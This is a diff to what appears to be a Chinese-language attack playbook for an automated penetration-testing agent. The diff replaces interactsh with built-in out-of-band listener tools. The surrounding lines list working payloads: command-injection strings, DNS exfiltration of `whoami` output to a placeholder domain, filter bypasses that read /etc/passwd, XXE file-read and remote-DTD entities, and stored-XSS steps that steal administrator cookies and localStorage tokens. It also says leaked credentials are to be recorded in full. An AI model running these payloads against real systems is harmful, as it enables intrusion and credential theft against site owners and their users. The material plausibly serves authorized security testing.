@@ -39,7 +39,7 @@ tags:
 
 ### 命令注入
 - 载荷：`; id`、`| id`、`|| id`、`&& id`、`$(id)`、`` `id` ``、`%0a id`；
-- 无回显时：时间盲 `; sleep 5`、DNS 外带 `; nslookup $(whoami).<oob域>`（用 interactsh）；
+- 无回显时：时间盲 `; sleep 5`、DNS 外带 `; nslookup $(whoami).<oob域>`（使用 ARTEX 内建 `listener_start` / `oast_token`；egress-guard 沙箱禁止未登记的公网 OAST 域名）；
 - 绕空格：`$IFS`、`${IFS}`、`%09`；绕关键字：`c\at /etc/passwd`、`tac`、`nl`、`rev`；
 - 结论证据：命令回显原文（whoami/id/hostname），不要只报「疑似」。
 
@@ -51,7 +51,7 @@ tags:
 
 ### XXE
 - 经典：`<!DOCTYPE x [<!ENTITY e SYSTEM "file:///etc/passwd">]><x>&e;</x>`；
-- OOB：`<!ENTITY % p SYSTEM "http://<oob>/x.dtd">%p;`（interactsh 收 DNS/HTTP）；
+- OOB：`<!ENTITY % p SYSTEM "http://<oob>/x.dtd">%p;`（使用 `listener_start` / `oast_token` 或 `web_burp_generate_collaborator` 收 DNS/HTTP）；
 - 盲 XXE 走 DNS 即可证明解析成功；读文件内容属 L3 证据。
 
 ### NoSQL（Mongo）
@@ -87,7 +87,7 @@ tags:
 
 - XSS：HTML/属性/JS 上下文分别构造；DOM XSS 看 `innerHTML`/`document.write`/`eval`；客户端漏洞必须在真实浏览器/Headless Chromium 中证实可达且执行（raw socket 可发但浏览器会自动 percent-encode 的路径、或被 WAF 403 拦截未绕过的载荷只写 `record_fact`，不得当已执行 XSS 上报）；
 - 存储型 XSS（客服/工单/IM）：消息经 WebSocket/STOMP 进入 agent 面板，`innerHTML` 渲染 →
-  在**管理员浏览器**执行；payload 目标 `document.cookie`、`localStorage` token，外带用 interactsh；
+  在**管理员浏览器**执行；payload 目标 `document.cookie`、`localStorage` token，外带用 ARTEX `listener_start` / `oast_token`（或 `web_burp_generate_collaborator`）；
 - CSP 绕过：JSONP 端点、AngularJS CDN 白名单、`base-uri` 缺失；
 - 前端泄露：sourcemap（`.js.map`）、硬编码密钥/AK/SK、内部接口地址、测试环境域名——
   立即落 fact（凭据全文），并纳入后续测试。
